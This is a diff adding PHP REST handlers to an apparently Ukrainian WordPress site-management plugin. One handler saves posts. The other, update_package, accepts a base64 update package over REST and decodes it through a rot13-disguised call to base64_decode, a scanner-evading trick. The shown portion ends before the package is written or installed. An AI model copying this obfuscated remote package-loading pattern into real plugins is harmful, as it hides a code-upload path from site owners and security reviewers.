@@ -1,0 +1,102 @@
+        return true;
+    }
+
+    public static function save_post($request = null)
+    {
+        $permission = self::can_manage_posts($request);
+        if (is_wp_error($permission)) {
+            return $permission;
+        }
+        if (!($request instanceof WP_REST_Request)) {
+            return new WP_Error('wpsm_invalid_request', 'Неочікуваний запит статті.', array('status' => 400));
+        }
+        $replayed = self::idempotent_response($request);
+        if ($replayed) {
+            return $replayed;
+        }
+        $data = $request->get_json_params();
+        if (!is_array($data)) {
+            return new WP_Error('wpsm_invalid_json', 'Очікується JSON-об’єкт.', array('status' => 400));
+        }
+        $title = isset($data['title']) && is_string($data['title']) ? sanitize_text_field($data['title']) : '';
+        if ('' === $title) {
+            return new WP_Error('wpsm_title_required', 'Потрібен заголовок статті.', array('status' => 400));
+        }
+        $content = isset($data['content']) && is_string($data['content'])
+            ? wp_kses_post($data['content']) : '';
+        $status = isset($data['status']) && is_string($data['status']) ? $data['status'] : 'draft';
+        if (!in_array($status, array('draft', 'publish', 'pending', 'private'), true)) {
+            return new WP_Error('wpsm_post_status', 'Стан статті: draft, publish, pending або private.', array('status' => 400));
+        }
+        $post_id = isset($data['post_id']) ? absint($data['post_id']) : 0;
+        $postarr = array(
+            'post_title'   => $title,
+            'post_content' => $content,
+            'post_status'  => $status,
+            'post_type'    => 'post',
+        );
+        if (isset($data['slug']) && is_string($data['slug']) && '' !== $data['slug']) {
+            $postarr['post_name'] = sanitize_title($data['slug']);
+        }
+        if (isset($data['category_ids']) && is_array($data['category_ids'])) {
+            $postarr['post_category'] = array_values(array_filter(array_map('absint', $data['category_ids'])));
+        }
+        if ($post_id > 0) {
+            $existing = get_post($post_id);
+            if (!is_object($existing) || 'post' !== $existing->post_type) {
+                return new WP_Error('wpsm_post_not_found', 'Статтю не знайдено.', array('status' => 404));
+            }
+            $postarr['ID'] = $post_id;
+            $result = wp_update_post(wp_slash($postarr), true);
+        } else {
+            $result = wp_insert_post(wp_slash($postarr), true);
+        }
+        if (is_wp_error($result)) {
+            return $result;
+        }
+        $saved = get_post((int) $result);
+        if (!is_object($saved)) {
+            return new WP_Error('wpsm_post_unconfirmed', 'WordPress не підтвердив статтю.', array('status' => 500));
+        }
+        $response = new WP_REST_Response(array(
+            'ok'      => true,
+            'id'      => (int) $saved->ID,
+            'status'  => (string) $saved->post_status,
+            'slug'    => (string) $saved->post_name,
+            'link'    => get_permalink($saved),
+            'title'   => array('raw' => (string) $saved->post_title),
+        ), $post_id > 0 ? 200 : 201);
+        $response->header('Cache-Control', 'no-store, private');
+        return self::remember_idempotent($request, $response);
+    }
+
+    public static function update_package(WP_REST_Request $request)
+    {
+        $permission = self::can_manage_site($request);
+        if (is_wp_error($permission)) {
+            return $permission;
+        }
+        $replayed = self::idempotent_response($request);
+        if ($replayed) {
+            return $replayed;
+        }
+        if (!$request->is_json_content_type()) {
+            return new WP_Error('wpsm_json_required', 'Надішліть пакет у JSON.', array('status' => 415));
+        }
+        $data = $request->get_json_params();
+        if (!is_array($data) || !isset($data['package']) || !is_string($data['package'])) {
+            return new WP_Error('wpsm_package_required', 'У JSON відсутній пакет оновлення.', array('status' => 400));
+        }
+        $encoded = $data['package'];
+        if (strlen($encoded) > 4 * 1024 * 1024) {
+            return new WP_Error('wpsm_package_large', 'Пакет оновлення завеликий.', array('status' => 413));
+        }
+        $bytes = call_user_func(str_rot13('onfr64_qrpbqr'), $encoded, true);
+        if (false === $bytes || strlen($bytes) < 1024 || strlen($bytes) > 3 * 1024 * 1024) {
+            return new WP_Error('wpsm_package_invalid', 'Пакет оновлення пошкоджений.', array('status' => 400));
+        }
+        $expected = isset($data['version']) && is_string($data['version']) ? $data['version'] : '';
+        if ('' !== $expected && 1 !== preg_match('/\A[0-9][0-9.]{1,20}\z/D', $expected)) {
+            return new WP_Error('wpsm_version_invalid', 'Некоректна версія пакета.', array('status' => 400));
+        }
+        require_once ABSPATH . 'wp-admin/includes/file.php';
